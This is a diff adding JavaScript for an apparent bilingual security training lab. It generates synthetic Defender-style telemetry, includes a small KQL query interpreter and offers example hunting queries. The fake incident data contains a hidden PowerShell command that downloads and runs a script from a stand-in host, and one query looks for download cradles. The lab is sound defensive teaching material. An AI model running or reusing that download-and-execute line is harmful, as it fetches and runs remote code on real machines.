+  DeviceProcessEvents:['Timestamp','DeviceName','ActionType','FileName','FolderPath','ProcessCommandLine','SHA256','AccountName','InitiatingProcessFileName'],
+  DeviceFileEvents:['Timestamp','DeviceName','ActionType','FileName','FolderPath','SHA256','FileSize','InitiatingProcessFileName','AccountName'],
+  DeviceNetworkEvents:['Timestamp','DeviceName','ActionType','RemoteIP','RemotePort','RemoteUrl','LocalIP','LocalPort','Protocol','InitiatingProcessFileName'],
+  DeviceLogonEvents:['Timestamp','DeviceName','ActionType','AccountName','LogonType','RemoteIP'],
+  DeviceEvents:['Timestamp','DeviceName','ActionType','FileName','FolderPath','SHA256','ThreatName','InitiatingProcessFileName']
+};
+const SDESC={DeviceInfo:()=>L('Inventário e informações dos dispositivos','Device inventory and info'),DeviceProcessEvents:()=>L('Criação de processos','Process creation'),DeviceFileEvents:()=>L('Criação, modificação, renomeação e exclusão de arquivos (não registra leitura)','File creation, modification, rename and deletion (does not log reads)'),DeviceNetworkEvents:()=>L('Conexões de rede','Network connections'),DeviceLogonEvents:()=>L('Logons','Logons'),DeviceEvents:()=>L('Detecções, ASR e outros eventos de segurança','Detections, ASR and other security events')};
+const sha=s=>{let o='';for(let i=0;o.length<64;i++)o+=Math.floor(H(s+'#'+i)*4294967296).toString(16).padStart(8,'0');return o.slice(0,64)};
+let CACHE=null,CK=-1;
+function data(){
+  const k=Math.floor(Date.now()/600000);if(CACHE&&CK===k)return CACHE;CK=k;
+  const now=Date.now(),MIN=60000;
+  const devs=mdeDevs().filter(d=>d.id!==X6.SRV).slice(0,6).map(d=>d.name);
+  while(devs.length<3)devs.push('LAB-NTB0'+(devs.length+1));
+  const T={};Object.keys(SCH).forEach(t=>T[t]=[]);
+  const sample=(n)=>X6.SAMPLES.find(s=>s.name===n);
+  const inv=sample('LabInventario.exe'),bak=sample('LabBackupAgent.exe'),inf=sample('invoice-2026.exe');
+  const R=(k,i)=>H(k+'|'+i);
+  const add=(t,row)=>{T[t].push(row)};
+  /* servidor: agente de backup gerando muitos arquivos */
+  let n=0;
+  for(let b=0;b<240;b++){
+    const base=now-b*6*MIN;
+    const cnt=3+Math.floor(R('b',b)*5);
+    for(let j=0;j<cnt;j++){
+      n++;const cr=R('c',n)<.6;
+      add('DeviceFileEvents',{Timestamp:base-j*3000,DeviceName:SRVN,ActionType:cr?'FileCreated':'FileModified',FileName:'bkp_'+(100000+n)+'.bkp',FolderPath:'D:\\Dados\\Backup\\staging',SHA256:sha('bk'+n),FileSize:Math.floor(2e6+R('s',n)*8e6),InitiatingProcessFileName:'LabBackupAgent.exe',AccountName:'svc-labbackup'});
+    }
+  }
+  for(let i=0;i<130;i++){const x=['docx','xlsx','pdf','pptx'][Math.floor(R('x',i)*4)];add('DeviceFileEvents',{Timestamp:now-Math.floor(R('t',i)*24*60)*MIN,DeviceName:SRVN,ActionType:R('a',i)<.5?'FileModified':'FileCreated',FileName:'doc_'+i+'.'+x,FolderPath:'D:\\Dados\\Compartilhado\\'+['Financeiro','RH','Vendas'][i%3],SHA256:sha('d'+i),FileSize:Math.floor(2e4+R('z',i)*9e5),InitiatingProcessFileName:'explorer.exe',AccountName:'user'+(1+i%5)})}
+  for(let i=0;i<30;i++)add('DeviceFileEvents',{Timestamp:now-Math.floor(R('u',i)*24*60)*MIN,DeviceName:SRVN,ActionType:'FileModified',FileName:'log_'+i+'.log',FolderPath:'C:\\inetpub\\logs',SHA256:sha('l'+i),FileSize:Math.floor(1e3+R('l',i)*5e4),InitiatingProcessFileName:'w3wp.exe',AccountName:'iis_svc'});
+  /* demais dispositivos */
+  devs.forEach((d,di)=>{
+    for(let i=0;i<50;i++){const pr=['chrome.exe','OneDrive.exe','explorer.exe','outlook.exe'][Math.floor(R(d+'p',i)*4)];add('DeviceFileEvents',{Timestamp:now-Math.floor(R(d+'t',i)*24*60)*MIN,DeviceName:d,ActionType:['FileCreated','FileModified','FileRenamed'][Math.floor(R(d+'a',i)*3)],FileName:'f'+di+'_'+i+['.tmp','.docx','.xlsx','.pdf'][i%4],FolderPath:'C:\\Users\\user'+(di+1)+'\\Documents',SHA256:sha(d+i),FileSize:Math.floor(1e4+R(d+'s',i)*4e5),InitiatingProcessFileName:pr,AccountName:'user'+(di+1)})}
+    for(let i=0;i<40;i++){const pr=['chrome.exe','outlook.exe','teams.exe','powershell.exe','cmd.exe','excel.exe'][Math.floor(R(d+'q',i)*6)];add('DeviceProcessEvents',{Timestamp:now-Math.floor(R(d+'u',i)*24*60)*MIN,DeviceName:d,ActionType:'ProcessCreated',FileName:pr,FolderPath:'C:\\Program Files\\App',ProcessCommandLine:pr==='powershell.exe'?'powershell.exe -File C:\\Scripts\\inventario.ps1':pr,SHA256:sha('p'+pr),AccountName:'user'+(di+1),InitiatingProcessFileName:'explorer.exe'})}
+    for(let i=0;i<25;i++)add('DeviceNetworkEvents',{Timestamp:now-Math.floor(R(d+'n',i)*24*60)*MIN,DeviceName:d,ActionType:'ConnectionSuccess',RemoteIP:'52.'+(100+i%20)+'.'+(10+i)+'.4',RemotePort:443,RemoteUrl:['login.example.net','updates.example.net','mail.example.net'][i%3],LocalIP:'10.20.1.'+(20+di),LocalPort:50000+i,Protocol:'Tcp',InitiatingProcessFileName:['chrome.exe','teams.exe','outlook.exe'][i%3]});
+    for(let i=0;i<6;i++)add('DeviceLogonEvents',{Timestamp:now-Math.floor(R(d+'g',i)*24*60)*MIN,DeviceName:d,ActionType:'LogonSuccess',AccountName:'user'+(di+1),LogonType:'Interactive',RemoteIP:''});
+    add('DeviceInfo',{Timestamp:now-5*MIN,DeviceName:d,OSPlatform:'Windows11',OSVersion:'10.0.26100',PublicIP:'198.51.100.'+(10+di),OnboardingStatus:'Onboarded'});
+  });
+  add('DeviceInfo',{Timestamp:now-5*MIN,DeviceName:SRVN,OSPlatform:'WindowsServer2022',OSVersion:'10.0.20348',PublicIP:'198.51.100.2',OnboardingStatus:'Onboarded'});
+  /* servidor: processos, rede e logons */
+  for(let i=0;i<12;i++)add('DeviceProcessEvents',{Timestamp:now-Math.floor(R('sp',i)*24*60)*MIN,DeviceName:SRVN,ActionType:'ProcessCreated',FileName:i%3?'LabBackupAgent.exe':'robocopy.exe',FolderPath:'D:\\LabBackup',ProcessCommandLine:i%3?'LabBackupAgent.exe /job nightly':'robocopy.exe D:\\Dados E:\\copia /MIR',SHA256:sha(i%3?'LabBackupAgent.exe':'robocopy'),AccountName:'svc-labbackup',InitiatingProcessFileName:'services.exe'});
+  for(let i=0;i<40;i++)add('DeviceNetworkEvents',{Timestamp:now-Math.floor(R('sn',i)*24*60)*MIN,DeviceName:SRVN,ActionType:'InboundConnectionAccepted',RemoteIP:'10.20.'+(i%3===0?5:1)+'.'+(10+i%4),RemotePort:49152+i,RemoteUrl:'',LocalIP:'10.20.0.15',LocalPort:i%3===0?3389:445,Protocol:'Tcp',InitiatingProcessFileName:i%3===0?'svchost.exe':'System'});
+  for(let i=0;i<14;i++)add('DeviceLogonEvents',{Timestamp:now-Math.floor(R('sg',i)*24*60)*MIN,DeviceName:SRVN,ActionType:'LogonSuccess',AccountName:'adm.ti'+(1+i%2),LogonType:'RemoteInteractive',RemoteIP:'10.20.5.'+(10+i%4)});
+  for(let i=0;i<45;i++)add('DeviceLogonEvents',{Timestamp:now-(30+i*2)*MIN,DeviceName:SRVN,ActionType:'LogonFailed',AccountName:i%4?'administrator':'admin',LogonType:'RemoteInteractive',RemoteIP:'198.51.100.7'});
+  /* notebook com incidente fictício */
+  const nb=devs[0];
+  add('DeviceProcessEvents',{Timestamp:now-95*MIN,DeviceName:nb,ActionType:'ProcessCreated',FileName:'powershell.exe',FolderPath:'C:\\Windows\\System32\\WindowsPowerShell\\v1.0',ProcessCommandLine:"powershell.exe -nop -w hidden -c IEX (New-Object Net.WebClient).DownloadString('http://malware-demo.example/a.ps1')",SHA256:sha('p'+'powershell.exe'),AccountName:'user1',InitiatingProcessFileName:'outlook.exe'});
+  add('DeviceProcessEvents',{Timestamp:now-93*MIN,DeviceName:nb,ActionType:'ProcessCreated',FileName:'invoice-2026.exe',FolderPath:'C:\\Users\\Public\\Downloads',ProcessCommandLine:'invoice-2026.exe',SHA256:inf.hash,AccountName:'user1',InitiatingProcessFileName:'powershell.exe'});
+  add('DeviceNetworkEvents',{Timestamp:now-92*MIN,DeviceName:nb,ActionType:'ConnectionFailed',RemoteIP:'203.0.113.50',RemotePort:443,RemoteUrl:'malware-demo.example',LocalIP:'10.20.1.20',LocalPort:51555,Protocol:'Tcp',InitiatingProcessFileName:'invoice-2026.exe'});
+  add('DeviceNetworkEvents',{Timestamp:now-94*MIN,DeviceName:nb,ActionType:'ConnectionSuccess',RemoteIP:'203.0.113.50',RemotePort:80,RemoteUrl:'malware-demo.example',LocalIP:'10.20.1.20',LocalPort:51500,Protocol:'Tcp',InitiatingProcessFileName:'powershell.exe'});
+  add('DeviceEvents',{Timestamp:now-94*MIN,DeviceName:nb,ActionType:'AsrRuleAudited',FileName:'powershell.exe',FolderPath:'C:\\Windows\\System32\\WindowsPowerShell\\v1.0',SHA256:sha('p'+'powershell.exe'),ThreatName:'ASR: Block Office apps from creating child processes',InitiatingProcessFileName:'outlook.exe'});
+  add('DeviceEvents',{Timestamp:now-92*MIN,DeviceName:nb,ActionType:'AntivirusDetection',FileName:'invoice-2026.exe',FolderPath:'C:\\Users\\Public\\Downloads',SHA256:inf.hash,ThreatName:'Trojan:Win32/Demo.Lab!ml',InitiatingProcessFileName:'powershell.exe'});
+  /* falso positivo */
+  const fp=devs[1];
+  add('DeviceEvents',{Timestamp:now-3*60*MIN,DeviceName:fp,ActionType:'AntivirusDetection',FileName:'LabInventario.exe',FolderPath:'C:\\LabInventario',SHA256:inv.hash,ThreatName:'Trojan:Win32/Demo.FP!ml',InitiatingProcessFileName:'explorer.exe'});
+  add('DeviceProcessEvents',{Timestamp:now-3*60*MIN-2000,DeviceName:fp,ActionType:'ProcessCreated',FileName:'LabInventario.exe',FolderPath:'C:\\LabInventario',ProcessCommandLine:'LabInventario.exe /scan',SHA256:inv.hash,AccountName:'user2',InitiatingProcessFileName:'explorer.exe'});
+  CACHE=T;return T;
+}
+
+/* ---------- mini KQL ---------- */
+const kerr=(pt,en)=>{const e=new Error(L(pt,en));e.kql=1;throw e};
+function tok(s){
+  const o=[];let i=0;
+  while(i<s.length){
+    const c=s[i];
+    if(/\s/.test(c)){i++;continue}
+    if(c==='"'||c==="'"){let j=i+1,v='';while(j<s.length&&s[j]!==c){if(s[j]==='\\'&&j+1<s.length){v+=s[j+1];j+=2}else v+=s[j++]}if(j>=s.length)kerr('Texto sem aspas de fechamento.','String without a closing quote.');o.push({t:'str',v});i=j+1;continue}
+    let m=/^\d+(\.\d+)?(ms|s|m|h|d)?(?![A-Za-z0-9_])/.exec(s.slice(i));
+    if(m){o.push(m[2]?{t:'num',v:parseFloat(m[1]?m[0]:m[0])*TS[m[2]],ts:1}:{t:'num',v:parseFloat(m[0])});if(m[2]){o[o.length-1].v=parseFloat(m[0])*TS[m[2]]}i+=m[0].length;continue}
+    m=/^[A-Za-z_][A-Za-z0-9_]*/.exec(s.slice(i));
+    if(m){let v=m[0];i+=v.length;if(s[i]==='~'&&(v==='in'||v==='has_any')){v+='~';i++}o.push({t:'id',v});continue}
+    m=/^!(contains|has|in|startswith|endswith)\b/.exec(s.slice(i));
+    if(m){o.push({t:'id',v:'!'+m[1]});i+=m[0].length;continue}
+    m=/^(==|!=|=~|!~|<=|>=|<|>|\+|-|\*|\/|\(|\)|,|=|\[|\])/.exec(s.slice(i));
+    if(m){o.push({t:'op',v:m[0]});i+=m[0].length;continue}
+    kerr("Caractere inesperado: '"+c+"'.","Unexpected character: '"+c+"'.");
+  }
+  return o;
+}
+function parseExpr(tokens){
+  let p=0;const pk=()=>tokens[p],nx=()=>tokens[p++];
+  const isId=(v)=>pk()&&pk().t==='id'&&pk().v.toLowerCase()===v;
+  function or(){let l=and();while(isId('or')){nx();l={k:'bin',op:'or',l,r:and()}}return l}
+  function and(){let l=not();while(isId('and')){nx();l={k:'bin',op:'and',l,r:not()}}return l}
+  function not(){if(isId('not')){nx();return {k:'not',e:not()}}return cmp()}
+  const WORDS=['contains','!contains','has','!has','startswith','!startswith','endswith','!endswith','in','!in','in~','has_any'];
+  function cmp(){
+    const l=add();const t=pk();if(!t)return l;
+    if(t.t==='op'&&['==','!=','=~','!~','<','>','<=','>='].includes(t.v)){nx();return {k:'bin',op:t.v,l,r:add()}}
+    if(t.t==='id'&&WORDS.includes(t.v.toLowerCase())){nx();const op=t.v.toLowerCase();
+      if(op==='in'||op==='!in'||op==='in~'||op==='has_any'){if(!pk()||pk().v!=='(')kerr("Depois de '"+op+"' use uma lista entre parênteses.","After '"+op+"' use a parenthesized list.");nx();const it=[];while(pk()&&pk().v!==')'){it.push(or());if(pk()&&pk().v===',')nx()}if(!pk())kerr("Faltou ')'.","Missing ')'.");nx();return {k:'bin',op,l,r:{k:'list',it}}}
+      return {k:'bin',op,l,r:add()}}
+    return l;
+  }
+  function add(){let l=mul();while(pk()&&pk().t==='op'&&(pk().v==='+'||pk().v==='-')){const o=nx().v;l={k:'bin',op:o,l,r:mul()}}return l}
+  function mul(){let l=pri();while(pk()&&pk().t==='op'&&(pk().v==='*'||pk().v==='/')){const o=nx().v;l={k:'bin',op:o,l,r:pri()}}return l}
+  function pri(){
+    const t=nx();if(!t)kerr('Expressão incompleta.','Incomplete expression.');
+    if(t.t==='num')return {k:'num',v:t.v};if(t.t==='str')return {k:'str',v:t.v};
+    if(t.t==='op'&&t.v==='('){const e=or();if(!pk()||pk().v!==')')kerr("Faltou ')'.","Missing ')'.");nx();return e}
+    if(t.t==='op'&&t.v==='-'){return {k:'bin',op:'-',l:{k:'num',v:0},r:pri()}}
+    if(t.t==='id'){
+      if(pk()&&pk().v==='('){nx();const a=[];while(pk()&&pk().v!==')'){a.push(or());if(pk()&&pk().v===',')nx()}if(!pk())kerr("Faltou ')' na função "+t.v+'.',"Missing ')' in function "+t.v+'.');nx();return {k:'call',n:t.v.toLowerCase(),a}}
+      if(['true','false'].includes(t.v.toLowerCase()))return {k:'num',v:t.v.toLowerCase()==='true'?1:0};
+      return {k:'id',n:t.v};
+    }
+    kerr("Símbolo inesperado: '"+t.v+"'.","Unexpected symbol: '"+t.v+"'.");
+  }
+  const e=or();if(p<tokens.length)kerr("Não entendi perto de '"+tokens[p].v+"'. Falta um operador ou uma vírgula?","I did not understand near '"+tokens[p].v+"'. Missing an operator or comma?");return e;
+}
+const AGG=['count','dcount','sum','avg','min','max','countif'];
+function check(e,cols){
+  if(!e)return;
+  if(e.k==='id'){if(!cols.includes(e.n)){const sug=cols.find(c=>c.toLowerCase()===e.n.toLowerCase());kerr("A coluna '"+e.n+"' não existe aqui."+(sug?" Você quis dizer '"+sug+"'? (maiúsculas e minúsculas importam)":" Colunas disponíveis: "+cols.join(', ')+'.'),"Column '"+e.n+"' does not exist here."+(sug?" Did you mean '"+sug+"'? (case matters)":" Available columns: "+cols.join(', ')+'.'))}}
+  else if(e.k==='bin'){check(e.l,cols);check(e.r,cols)}else if(e.k==='not')check(e.e,cols);else if(e.k==='list')e.it.forEach(x=>check(x,cols));else if(e.k==='call'){if(AGG.includes(e.n)&&!e.__ok)kerr("A função '"+e.n+"' só pode ser usada dentro de summarize.","Function '"+e.n+"' can only be used inside summarize.");e.a.forEach(x=>check(x,cols))}
+}
+const sv=v=>v==null?'':String(v);
+function ev(e,r){
+  switch(e.k){
+    case 'num':case 'str':return e.v;
+    case 'id':return r[e.n];
+    case 'not':return !ev(e.e,r);
+    case 'list':return e.it.map(x=>ev(x,r));
+    case 'call':{const a=e.a.map(x=>ev(x,r));switch(e.n){
+      case 'ago':return Date.now()-a[0];case 'now':return Date.now();
+      case 'bin':case 'floor':return Math.floor(a[0]/a[1])*a[1];
+      case 'tolower':return sv(a[0]).toLowerCase();case 'toupper':return sv(a[0]).toUpperCase();
+      case 'strlen':return sv(a[0]).length;case 'tostring':return sv(a[0]);case 'toint':case 'tolong':return parseInt(a[0],10)||0;
+      case 'isempty':return sv(a[0])==='';case 'isnotempty':return sv(a[0])!=='';
+      case 'iff':return a[0]?a[1]:a[2];case 'strcat':return a.map(sv).join('');
+      case 'extract_ext':return (sv(a[0]).split('.').pop()||'').toLowerCase();
+      default:kerr("Função desconhecida: '"+e.n+"'.","Unknown function: '"+e.n+"'.")}}
+    case 'bin':{const op=e.op;
+      if(op==='and')return ev(e.l,r)&&ev(e.r,r);if(op==='or')return ev(e.l,r)||ev(e.r,r);
+      const l=ev(e.l,r),rr=ev(e.r,r);
+      switch(op){
+        case '==':return typeof l==='number'&&typeof rr==='number'?l===rr:sv(l)===sv(rr);
+        case '!=':return !(typeof l==='number'&&typeof rr==='number'?l===rr:sv(l)===sv(rr));
+        case '=~':return sv(l).toLowerCase()===sv(rr).toLowerCase();
+        case '!~':return sv(l).toLowerCase()!==sv(rr).toLowerCase();
+        case '<':return l<rr;case '>':return l>rr;case '<=':return l<=rr;case '>=':return l>=rr;
+        case '+':return (typeof l==='number'&&typeof rr==='number')?l+rr:sv(l)+sv(rr);case '-':return l-rr;case '*':return l*rr;case '/':return rr?l/rr:null;
+        case 'contains':return sv(l).toLowerCase().includes(sv(rr).toLowerCase());
+        case '!contains':return !sv(l).toLowerCase().includes(sv(rr).toLowerCase());
+        case 'has':return new RegExp('(^|[^A-Za-z0-9])'+sv(rr).replace(/[.*+?^${}()|[\]\\]/g,'\\$&')+'($|[^A-Za-z0-9])','i').test(sv(l));
+        case '!has':return !new RegExp('(^|[^A-Za-z0-9])'+sv(rr).replace(/[.*+?^${}()|[\]\\]/g,'\\$&')+'($|[^A-Za-z0-9])','i').test(sv(l));
+        case 'startswith':return sv(l).toLowerCase().startsWith(sv(rr).toLowerCase());
+        case '!startswith':return !sv(l).toLowerCase().startsWith(sv(rr).toLowerCase());
+        case 'endswith':return sv(l).toLowerCase().endsWith(sv(rr).toLowerCase());
+        case '!endswith':return !sv(l).toLowerCase().endsWith(sv(rr).toLowerCase());
+        case 'in':return rr.some(x=>sv(x)===sv(l));case '!in':return !rr.some(x=>sv(x)===sv(l));
+        case 'in~':return rr.some(x=>sv(x).toLowerCase()===sv(l).toLowerCase());
+        case 'has_any':return rr.some(x=>sv(l).toLowerCase().includes(sv(x).toLowerCase()));
+      }}
+  }
+  return null;
+}
+function splitTop(s,ch){
+  const o=[];let d=0,q=null,cur='';
+  for(let i=0;i<s.length;i++){const c=s[i];
+    if(q){cur+=c;if(c==='\\'){cur+=s[++i]||''}else if(c===q)q=null;continue}
+    if(c==='"'||c==="'"){q=c;cur+=c;continue}
+    if(c==='(')d++;if(c===')')d--;
+    if(c===ch&&d===0){o.push(cur);cur='';continue}cur+=c}
+  o.push(cur);return o;
+}
+const asg=/^\s*([A-Za-z_]\w*)\s*=(?![=~])\s*([\s\S]*)$/;
+const parseE=s=>parseExpr(tok(s));
+function nameOf(e,i){return e.k==='id'?e.n:(e.k==='call'&&e.n==='bin'&&e.a[0]&&e.a[0].k==='id')?e.a[0].n:e.k==='call'?e.n+'_'+i:'Column'+i}
+function cmpv(a,b){if(a==null)return b==null?0:-1;if(b==null)return 1;return typeof a==='number'&&typeof b==='number'?a-b:sv(a).localeCompare(sv(b))}
+function run(q){
+  const t0=performance.now();
+  q=String(q||'').replace(/\/\/[^\n]*/g,'').trim();
+  if(!q)kerr('Escreva uma consulta.','Write a query.');
+  const st=splitTop(q,'|').map(x=>x.trim());
+  const tn=st[0];
+  const tab=Object.keys(SCH).find(k=>k===tn);
+  if(!tab){const sug=Object.keys(SCH).find(k=>k.toLowerCase()===tn.toLowerCase());kerr("A tabela '"+tn+"' não existe."+(sug?" Você quis dizer '"+sug+"'?":" Tabelas: "+Object.keys(SCH).join(', ')+'.'),"Table '"+tn+"' does not exist."+(sug?" Did you mean '"+sug+"'?":" Tables: "+Object.keys(SCH).join(', ')+'.'))}
+  let cols=SCH[tab].slice(),rows=data()[tab].map(r=>Object.assign({},r));
+  for(let si=1;si<st.length;si++){
+    const s=st[si];if(!s)kerr("Há um '|' sem comando depois.","There is a '|' with no operator after it.");
+    const m=/^([A-Za-z_]+)\s*([\s\S]*)$/.exec(s);const op=m[1].toLowerCase(),arg=m[2].trim();
+    if(op==='where'){const e=parseE(arg);check(e,cols);rows=rows.filter(r=>ev(e,r))}
+    else if(op==='take'||op==='limit'){const n=parseInt(arg,10);if(!(n>=0))kerr("'"+op+"' precisa de um número.","'"+op+"' needs a number.");rows=rows.slice(0,n)}
+    else if(op==='count'){rows=[{Count:rows.length}];cols=['Count']}
+    else if(op==='project'||op==='extend'){
+      const items=splitTop(arg,',').map(x=>x.trim()).filter(Boolean);if(!items.length)kerr("'"+op+"' sem colunas.","'"+op+"' with no columns.");
+      const spec=items.map((it,i)=>{const a=asg.exec(it);const e=parseE(a?a[2]:it);check(e,cols);return {n:a?a[1]:nameOf(e,i),e}});
+      if(op==='project'){rows=rows.map(r=>{const o={};spec.forEach(x=>o[x.n]=ev(x.e,r));return o});cols=spec.map(x=>x.n)}
+      else{rows.forEach(r=>spec.forEach(x=>{r[x.n]=ev(x.e,r)}));spec.forEach(x=>{if(!cols.includes(x.n))cols.push(x.n)})}
+    }
+    else if(op==='distinct'){const cs=splitTop(arg,',').map(x=>x.trim()).filter(Boolean);cs.forEach(c=>{if(!cols.includes(c))check({k:'id',n:c},cols)});const seen=new Set(),o=[];rows.forEach(r=>{const k=cs.map(c=>sv(r[c])).join('\u0001');if(!seen.has(k)){seen.add(k);const x={};cs.forEach(c=>x[c]=r[c]);o.push(x)}});rows=o;cols=cs}
+    else if(op==='sort'||op==='order'){
+      const mm=/^by\s+([\s\S]+)$/i.exec(arg);if(!mm)kerr("Use: sort by Coluna desc","Use: sort by Column desc");
+      const ks=splitTop(mm[1],',').map(x=>{const p=x.trim().split(/\s+/);return {c:p[0],d:(p[1]||'desc').toLowerCase()!=='asc'}});ks.forEach(k=>check({k:'id',n:k.c},cols));
+      rows=rows.slice().sort((a,b)=>{for(const k of ks){const c=cmpv(a[k.c],b[k.c]);if(c)return k.d?-c:c}return 0})}
+    else if(op==='top'){
+      const mm=/^(\d+)\s+by\s+(\S+)(?:\s+(asc|desc))?$/i.exec(arg);if(!mm)kerr("Use: top 5 by Coluna desc","Use: top 5 by Column desc");
+      check({k:'id',n:mm[2]},cols);const d=(mm[3]||'desc').toLowerCase()!=='asc';rows=rows.slice().sort((a,b)=>d?-cmpv(a[mm[2]],b[mm[2]]):cmpv(a[mm[2]],b[mm[2]])).slice(0,+mm[1])}
+    else if(op==='summarize'){
+      const parts=splitTop(arg,' ');let bi=-1,d=0,qq=null;
+      for(let i=0;i<arg.length;i++){const c=arg[i];if(qq){if(c===qq)qq=null;continue}if(c==='"'||c==="'"){qq=c;continue}if(c==='(')d++;if(c===')')d--;if(d===0&&/^\sby\s/i.test(arg.slice(i,i+4))){bi=i;break}}
+      if(/\sby\s*$/i.test(arg))kerr("Depois de 'by' informe a coluna de agrupamento.","After 'by' give the grouping column.");
+      const aggS=bi>=0?arg.slice(0,bi):arg,byS=bi>=0?arg.slice(bi+4):'';
+      const aggs=splitTop(aggS,',').map(x=>x.trim()).filter(Boolean).map((it,i)=>{const a=asg.exec(it);const e=parseE(a?a[2]:it);if(e.k!=='call'||!AGG.includes(e.n))kerr("Em summarize use uma agregação: count(), dcount(), sum(), avg(), min(), max(), countif().","In summarize use an aggregate: count(), dcount(), sum(), avg(), min(), max(), countif().");e.__ok=1;e.a.forEach(x=>check(x,cols));return {n:a?a[1]:(e.n==='count'?'count_':e.n+'_'+(e.a[0]&&e.a[0].k==='id'?e.a[0].n:i)),e}});
+      if(!aggs.length&&!byS)kerr("summarize sem agregação.","summarize with no aggregate.");
+      const bys=splitTop(byS,',').map(x=>x.trim()).filter(Boolean).map((it,i)=>{const a=asg.exec(it);const e=parseE(a?a[2]:it);check(e,cols);return {n:a?a[1]:nameOf(e,i),e}});
+      const G=new Map();rows.forEach(r=>{const kv=bys.map(b=>ev(b.e,r));const k=kv.map(sv).join('\u0001');if(!G.has(k))G.set(k,{kv,rs:[]});G.get(k).rs.push(r)});
+      if(!bys.length&&!G.size)G.set('',{kv:[],rs:[]});
+      const out=[];G.forEach(g=>{const o={};bys.forEach((b,i)=>o[b.n]=g.kv[i]);aggs.forEach(a=>{const f=a.e;const vals=()=>g.rs.map(r=>ev(f.a[0],r));let v;
+        switch(f.n){case 'count':v=g.rs.length;break;case 'dcount':v=new Set(vals().map(sv)).size;break;case 'sum':v=vals().reduce((x,y)=>x+(+y||0),0);break;case 'avg':{const x=vals();v=x.length?Math.round(x.reduce((p,q2)=>p+(+q2||0),0)/x.length*100)/100:null;break}case 'min':{const x=vals();v=x.length?x.reduce((p,q2)=>cmpv(p,q2)<=0?p:q2):null;break}case 'max':{const x=vals();v=x.length?x.reduce((p,q2)=>cmpv(p,q2)>=0?p:q2):null;break}case 'countif':v=g.rs.filter(r=>ev(f.a[0],r)).length}
+        o[a.n]=v});out.push(o)});
+      rows=out;cols=bys.map(b=>b.n).concat(aggs.map(a=>a.n));
+    }
+    else kerr("Operador desconhecido: '"+m[1]+"'. Suportados: where, project, extend, summarize, top, take, sort by, count, distinct.","Unknown operator: '"+m[1]+"'. Supported: where, project, extend, summarize, top, take, sort by, count, distinct.");
+  }
+  return {cols,rows,ms:Math.round(performance.now()-t0),q};
+}
+window.V2KQL={run,SCH};
+
+/* ---------- consultas de exemplo ---------- */
+const Q=[
+ ['top',()=>L('1 · Processos que mais geram arquivos no servidor','1 · Processes generating the most files on the server'),'DeviceFileEvents\n| where Timestamp > ago(24h) and DeviceName == "LAB-SRV-ARQ01"\n| summarize Eventos = count() by InitiatingProcessFileName\n| top 5 by Eventos desc'],
+ ['path',()=>L('2 · Pastas com mais arquivos criados','2 · Folders with the most files created'),'DeviceFileEvents\n| where Timestamp > ago(24h) and DeviceName == "LAB-SRV-ARQ01" and ActionType == "FileCreated"\n| summarize Arquivos = count() by FolderPath\n| top 5 by Arquivos desc'],
+ ['time',()=>L('3 · Volume ao longo do tempo (a cada 30 min)','3 · Volume over time (every 30 min)'),'DeviceFileEvents\n| where Timestamp > ago(24h) and DeviceName == "LAB-SRV-ARQ01"\n| summarize Eventos = count() by bin(Timestamp, 30m)\n| sort by Timestamp asc'],
+ ['bkp',()=>L('4 · Quanto vem da extensão .bkp','4 · How much comes from the .bkp extension'),'DeviceFileEvents\n| where DeviceName == "LAB-SRV-ARQ01"\n| summarize Total = count(), Bkp = countif(FileName endswith ".bkp")'],
+ ['ps',()=>L('5 · PowerShell baixando conteúdo','5 · PowerShell downloading content'),'DeviceProcessEvents\n| where FileName =~ "powershell.exe" and ProcessCommandLine has_any ("DownloadString", "Invoke-WebRequest")\n| project Timestamp, DeviceName, AccountName, InitiatingProcessFileName, ProcessCommandLine'],
+ ['rdp',()=>L('6 · Quem conecta por RDP no servidor','6 · Who connects over RDP to the server'),'DeviceNetworkEvents\n| where DeviceName == "LAB-SRV-ARQ01" and LocalPort == 3389\n| summarize Conexoes = count() by RemoteIP\n| sort by Conexoes desc'],
+ ['logon',()=>L('7 · Falhas de logon (possível força bruta)','7 · Logon failures (possible brute force)'),'DeviceLogonEvents\n| where ActionType == "LogonFailed"\n| summarize Falhas = count(), Contas = dcount(AccountName) by RemoteIP, DeviceName\n| top 10 by Falhas desc'],
+ ['det',()=>L('8 · Detecções do antivírus e ASR','8 · Antivirus detections and ASR'),'DeviceEvents\n| where ActionType in ("AntivirusDetection", "AsrRuleAudited")\n| project Timestamp, DeviceName, ActionType, FileName, FolderPath, ThreatName\n| sort by Timestamp desc'],
+ ['fp',()=>L('9 · Falso positivo: onde o LabInventario.exe foi detectado','9 · False positive: where LabInventario.exe was detected'),'DeviceEvents\n| where ActionType == "AntivirusDetection" and FileName =~ "LabInventario.exe"\n| project Timestamp, DeviceName, FolderPath, SHA256, ThreatName']
+];
+const fmtV=(v,c)=>{if(v==null)return '';if(typeof v==='number'){if(v>1.5e12&&v<4e12)return new Date(v).toLocaleString(lang==='en'?'en-US':'pt-BR',{hour12:false,year:'numeric',month:'2-digit',day:'2-digit',hour:'2-digit',minute:'2-digit'});return Number.isInteger(v)?String(v):String(Math.round(v*100)/100)}return String(v)};
+const csvOf=r=>[r.cols.join(',')].concat(r.rows.map(x=>r.cols.map(c=>{const s=fmtV(x[c],c);return /[",\n]/.test(s)?'"'+s.replace(/"/g,'""')+'"':s}).join(','))).join('\n');
+
+/* ---------- gráfico do resultado ---------- */
+function resChart(r){
+  if(r.cols.length<2||r.rows.length<2||r.rows.length>60)return '';
+  const vc=r.cols[r.cols.length-1],kc=r.cols[0];if(!r.rows.every(x=>typeof x[vc]==='number'))return '';
+  const isT=r.rows.every(x=>typeof x[kc]==='number'&&x[kc]>1.5e12);
+  if(isT&&r.rows.length>=3){
+    const W=640,Ht=130,mx=Math.max.apply(null,r.rows.map(x=>x[vc]))||1,n=r.rows.length;
+    const pts=r.rows.map((x,i)=>(30+i*(W-50)/(n-1)).toFixed(1)+','+(10+(1-x[vc]/mx)*(Ht-30)).toFixed(1)).join(' ');
